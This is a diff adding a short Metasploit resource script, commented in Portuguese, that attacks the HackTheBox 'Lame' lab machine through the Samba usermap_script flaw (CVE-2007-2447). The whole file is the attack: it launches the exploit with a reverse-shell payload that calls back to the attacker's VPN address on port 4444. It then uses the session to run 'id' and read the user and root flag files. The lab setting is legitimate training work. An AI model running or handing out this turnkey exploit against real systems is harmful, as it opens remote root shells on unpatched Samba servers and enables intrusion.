@@ -1,0 +1,14 @@
+# HackTheBox — Lame (CVE-2007-2447, Samba usermap_script)
+# Uso: msfconsole -q -r lame.rc   (troque <target> e <vpn-ip>)
+use exploit/multi/samba/usermap_script
+set RHOSTS <target>
+set LHOST <vpn-ip>
+set LPORT 4444
+set payload cmd/unix/reverse
+exploit -z
+sleep 8
+sessions -l
+# -c (minusculo) roda comando em shell comum; -C (maiusculo) e so Meterpreter
+sessions -c "id; hostname; cat /home/makis/user.txt; cat /root/root.txt" -i 1
+sleep 3
+exit -y
